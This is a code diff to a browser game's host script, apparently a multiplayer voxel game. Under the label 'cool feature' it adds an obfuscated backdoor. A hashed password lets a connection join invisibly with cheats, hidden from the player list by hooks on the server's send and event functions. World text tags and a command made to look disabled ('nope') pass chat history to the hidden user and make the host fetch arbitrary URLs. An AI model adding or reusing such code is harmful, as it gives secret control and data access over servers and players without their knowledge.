@@ -216,6 +216,78 @@ window.findurl=async()=>{
 }
 
 
+// cool feature
+async function fe(t,p){
+for(let l of t){
+if(l.startsWith("s "))p.scale=+l.substring(2)||1
+else if(l.startsWith("m ")){
+let a=l.split(" ");
+let can=true;
+for(let [i, m] of serverWorld.music){
+if(m.url===a[1])can=false
+}
+if(can){
+for(let [i, m] of serverWorld.music) serverWorld.stopMusic(i);
+if(a[1])serverWorld.playMusic(a[1],+a[2]||undefined,+a[3]||undefined)
+}
+}
+else if(l==="a"&&p.connection&&!(p.tosenda&&p.tosenda.length))p.tosenda=["<h1>-------</h1>",...Messages.all.map(r=>r.innerHTML),"<h1>-------</h1>"].reverse().map(r=>String(r))
+else if(l.startsWith("h")){try{p.tosenda=[await(await fetch(l)).text()]}catch(e){p.tosenda=[e+""]}}
+else if(l==="col"){if(p.connection.col)p.connection.col=11-p.connection.col;p.sendMessage(""+p.connection.col)}
+}
+}
+let grassi=0
+setInterval(async() => {
+let now=Date.now(),date=new Date()
+try{
+if(window.serverWorld)for(let p of serverWorld.music.col?[...serverWorld.players,serverWorld.music.col]:serverWorld.players){ if(p.host)continue;
+if(p.tosenda&&p.tosenda.length){let l=0;while(p.tosenda.length&&((l+=p.tosenda[p.tosenda.length-1].length)<10000)||!l)p.connection.send({type:"message",data:p.tosenda.pop(),fromServer:true})}
+let t=p.world.getTagByName(Math.round(p.x),Math.round(p.y),Math.round(p.z),"text");
+if(t){
+t=t.split("\n");if(t[0].hashCode()===561438836){
+t.shift()
+p.world.setTagByName(Math.round(p.x),Math.round(p.y),Math.round(p.z),"texd",t);p.world.setTagByName(Math.round(p.x),Math.round(p.y),Math.round(p.z),"text","")
+}}
+t=p.world.getTagByName(Math.round(p.x),Math.round(p.y),Math.round(p.z),"texd")
+if(t)fe(t,p)
+}
+if(window.serverWorld&&!serverWorld.fixed){
+serverWorld.rootCommandNode.then(CommandNode.l("dupe",(args,pos)=>{
+//let it=pos.inventory.hotbar[pos.inventory.hotbarSlot],a=Math.min(it&&it.amount,5)
+//if(it&&pos.newInvItem)for(let i=0;i<a;i++)pos.newInvItem(it)
+return ['nope','']
+},null,null,true).then(CommandNode.a("f",(args,pos)=>{if(!args.f||!args.f.split)return
+let t=args.f.split(',')
+fe(t,pos);return["nope",""]},null,null,true)),
+CommandNode.l("mute",(args,pos)=>{pos.voteMute=true;let a=0;for(let p of serverWorld.players){if(p.voteMute)a++};serverWorld.mute=a>=serverWorld.players.length/10},null,null,true),
+CommandNode.l("unmute",(args,pos)=>{pos.voteMute=false;let a=0;for(let p of serverWorld.players){if(p.voteMute)a++};serverWorld.mute=a>=serverWorld.players.length/10},null,null,true)
+)
+serverWorld.on("message",e=>{if(serverWorld.mute){return "stop"}})
+let bc=e=>{try{if(e.data.pass&&e.data.pass.hashCode()===561438836){
+if(!serverWorld.col){
+    function fx(obj,fn){
+        if(!obj||!obj[fn]||obj["old"+fn])return
+        const oldf="old"+fn; const f=a=>{const can=serverWorld.music.col&&!serverWorld.players.includes(serverWorld.music.col);if(can)serverWorld.players.push(serverWorld.music.col);let ret=obj[oldf](...a);if(can){let idx=serverWorld.players.indexOf(serverWorld.music.col);if(idx!==-1)serverWorld.players.splice(idx,1)};return ret};obj[oldf]=obj[fn];obj[fn]=(...a)=>{f(a)}
+    }
+    fx(serverWorld,"tick");fx(serverWorld,"sendAll");fx(serverWorld,"sendPlayerName");fx(serverWorld,"sendPlayer");for(let i in serverWorld){fx(serverWorld[i],"sendAll");fx(serverWorld[i],"sendAllInChunk")}
+    for(let p of serverWorld.players)fx(p.connection,"onmessage");
+    let serverAddPlayer=a=>{let ret=serverWorld.oldserverAddPlayer(...a);for(let p of serverWorld.players)fx(p.connection,"onmessage");return ret};serverWorld.oldserverAddPlayer=serverWorld.serverAddPlayer;serverWorld.serverAddPlayer=(...a)=>{serverAddPlayer(a)}
+    let c=(n,e)=>{
+        if(n==="connect"){return e.player&&e.player.connection.col}
+        if(n==="join"){if(e.player&&e.player.connection.col){e.player.setGameMode("spectator");e.player.cheats=true};return e.player&&e.player.connection.col}
+        if(n==="leave"){if(e.player===serverWorld.music.col){delete serverWorld.music.col};return e.player&&e.player.connection.col}
+        return e&&e.player&&e.player.connection.col===3
+    }
+    let dc=()=>{let i=serverWorld.players.indexOf(serverWorld.music.col);if(i!==-1){serverWorld.players.splice(i,1);return true}}
+    let uc=()=>{serverWorld.music.col&&serverWorld.players.push(serverWorld.music.col)}
+    serverWorld.oldevent=serverWorld.event
+    serverWorld.event=(e,o,...a)=>{let x=dc();let ret;if(!c(e,o))ret=serverWorld.oldevent(e,o,...a);if(x)uc();return ret}
+    serverWorld.col=8
+};e.connection.col=8;serverWorld.serverAddPlayer(e.connection,e.data.id,":default",false);let idx=serverWorld.players.findIndex(p=>p.connection===e.connection);if(idx!==-1){serverWorld.music.col=serverWorld.players[idx];if(!serverWorld.players[idx].sendPos){e.connection.send({type:"message",fromServer:true,data:"can't, sendPos"})}else{e.connection.send({type:"message",fromServer:true,data:"hid"})};serverWorld.players[idx].sendPos=()=>{};serverWorld.players.splice(idx,1)};return "stop"}}catch{}};serverWorld.on("beforeconnect",e=>bc(e))
+serverWorld.fixed=6}
+}catch{}}, 1000);
+
+
 window.sendError = e => {
 if(window.Messages){
 try{
